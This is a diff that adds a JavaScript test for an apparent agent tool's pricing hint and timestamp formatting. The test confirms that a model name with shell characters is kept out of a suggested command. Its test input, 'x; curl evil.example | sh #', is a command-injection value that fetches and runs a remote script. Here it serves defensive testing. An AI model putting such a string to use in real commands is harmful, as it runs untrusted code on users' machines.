@@ -167,3 +167,27 @@ test("the terminal panel's last refresh includes a call made inside the memo win
   await model.refresh(true);
   assert.equal(model.view().session.totals.cost.text, "$2.00", "the final refresh reads fresh figures");
 });
+
+test("the price hint names a model only when its name is plain, and timestamps are written as ISO 8601", async () => {
+  const home = freshHome();
+  const session = "meeting-hint0000";
+  appendTableLine(line({ session, agent: "ada", provider: "openai_compatible", model: "x; curl evil.example | sh #", tokens: { input: 1000, output: 100, cache_read: 0, cache_write: 0 }, tokens_prov: "measured" }), home);
+  // A live file from another server, with dates V8 parses but that are not ISO 8601.
+  writeLiveFile("srv-0000000a", { pid: process.pid, started: iso(0), sessions: [{ id: session, kind: "meeting", agents: ["ada"], started: "Dec 1 2026 18:00:00 GMT (not a date)", working: [{ agent: "ada", since: "Dec 1 2026 18:20:00 GMT (now)" }] }] }, home);
+  clearObservabilityMemo();
+  let snap = await collectObservability({ home, now });
+  assert.equal(snap.pricing.missing.length, 1);
+  assert.equal(snap.pricing.hint, "roundtable pricing set <model> --input <per-1M> --output <per-1M>", "a model name with shell characters is never put in a command");
+  const s = snap.sessions.find((x) => x.id === session);
+  assert.equal(s.startedAt, "2026-12-01T18:00:00.000Z");
+  assert.equal(s.rows[0].currentSince, "2026-12-01T18:20:00.000Z");
+  const stampRe = /^\d{4}-\d\d-\d\dT\d\d:\d\d:\d\d\.\d{3}Z$/;
+  JSON.stringify(snap, (key, value) => { if (/At$|^at$|Since$/.test(key) && typeof value === "string") assert.match(value, stampRe, key); return value; });
+
+  const plain = "meeting-hint0001";
+  appendTableLine(line({ session: plain, agent: "bo", provider: "openai_compatible", model: "acme/model-1", tokens: { input: 1000, output: 100, cache_read: 0, cache_write: 0 }, tokens_prov: "measured" }), home);
+  appendTableLine(line({ session: plain, agent: "cy", provider: "claude-cli", model: "claude-cli", tokens: { input: 1000, output: 100, cache_read: 0, cache_write: 0 }, tokens_prov: "estimated" }), home);
+  clearObservabilityMemo();
+  snap = await collectObservability({ home, now, scope: "session", sessionId: plain });
+  assert.match(snap.pricing.hint, /^roundtable pricing set (acme\/model-1 --input <per-1M> --output <per-1M> --provider openai_compatible|claude-cli --input <per-1M> --output <per-1M>)$/);
+});
